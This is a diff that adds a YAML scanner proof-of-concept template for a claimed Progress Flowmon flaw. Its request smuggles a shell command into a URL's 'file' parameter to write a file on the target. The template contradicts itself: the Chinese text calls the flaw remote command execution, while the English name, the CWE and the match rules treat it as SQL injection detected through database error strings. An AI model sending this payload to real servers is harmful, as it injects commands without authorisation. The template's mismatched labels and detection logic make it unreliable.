@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1479
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /service.pdfs/confluence?lang=en&file=$(echo+'dudesite'>dudesite.txt)
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - confluence
+Tags:
+  - rce
+  - auth-bypass
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ProgressFlowmon 远程命令执行
+    Description: |-
+      ProgressFlowmon是一整套用于网络映射、应用程序性能以及日志和配置管理的工具，以简化网络监控工作流程并减少MTTR。Flowmon 为安全运营能力提供异常检测、容量攻击检测、数据存储和流量分析。在其解决方案的保护伞下增加了新兴的网络性能监控供应商Flowmon。其confluence接口存在未授权的任意命令执行漏洞，攻击者可通过该漏洞控制服务器。
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="/css/themes/flowmon/"
+  en:
+    Name: ProgressFlowmon SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: ProgressFlowmon
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
